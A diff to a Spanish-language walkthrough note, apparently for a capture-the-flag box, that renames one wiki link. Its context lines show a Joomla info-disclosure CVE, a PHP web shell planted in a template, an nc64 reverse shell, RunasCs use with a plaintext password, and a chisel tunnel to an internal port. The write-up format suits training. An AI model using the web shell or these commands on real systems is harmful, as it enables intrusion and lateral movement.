@@ -36,7 +36,7 @@ Joomla → **CVE-2023-23752** (info disclosure, pass de BD `H0lOgrams...`) → `
 
 ## RCE y lateral — plantilla, RunasCs, chisel, macro
 
-> **Técnica:** [[MOC - Shells]] · [[RunasCs - ejecución como otro usuario]] · [[chisel - túnel reverso]] · [[LibreOffice macro - ejecución de código]]
+> **Técnica:** [[MOC - Shells]] · [[RunasCs - ejecución como otro usuario]] · [[chisel]] · [[LibreOffice macro - ejecución de código]]
 >
 > 1. Edito `Cassiopeia/index.php` con `<?php system($_GET['cmd']); ?>` → RCE como `web_account`; descargo `nc64.exe` → reverse shell.
 > 2. Con `playboy69`, `RunasCs.exe tstark playboy69 "nc64 ..."` → shell `tstark`. `netstat` revela el portal interno **8083**; lo expongo con `chisel R:8083:127.0.0.1:8083`.
